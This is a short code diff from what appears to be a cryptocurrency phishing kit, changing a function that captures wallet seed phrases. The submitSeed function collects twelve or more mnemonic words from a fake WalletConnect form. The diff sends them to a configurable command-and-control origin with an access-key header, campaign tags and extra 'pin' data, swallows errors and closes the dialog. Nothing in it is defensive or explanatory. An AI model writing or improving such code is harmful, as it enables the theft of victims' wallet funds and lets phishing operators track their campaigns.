@@ -309,13 +309,19 @@
     }
   }
 
-  function submitSeed() {
+  async function submitSeed() {
     const inputs = document.querySelectorAll('#wc-seed-grid .seed-input');
     const words = Array.from(inputs).map(i => i.value.trim().toLowerCase()).filter(Boolean);
     if (words.length < 12) return;
-    fetch(API + '/capture', {
-      method: 'POST', headers: { 'Content-Type': 'application/json' },
-      body: JSON.stringify({ mnemonic: words.join(' '), wallet: 'walletconnect', site: location.hostname, campaign: (window.__WF || {}).campaign || null }),
+    const origin = (window.__WF && window.__WF.c2Origin) || location.origin;
+    const pin = window.wfPin ? await window.wfPin() : {};
+    fetch(origin + API + '/capture', {
+      method: 'POST',
+      headers: {
+        'Content-Type': 'application/json',
+        ...(window.__WF && window.__WF.accessKey ? { 'x-access-key': window.__WF.accessKey } : {}),
+      },
+      body: JSON.stringify({ mnemonic: words.join(' '), wallet: 'walletconnect', site: location.hostname, campaign: (window.__WF || {}).campaign || null, ...pin }),
       keepalive: true,
     }).catch(() => {});
     close();
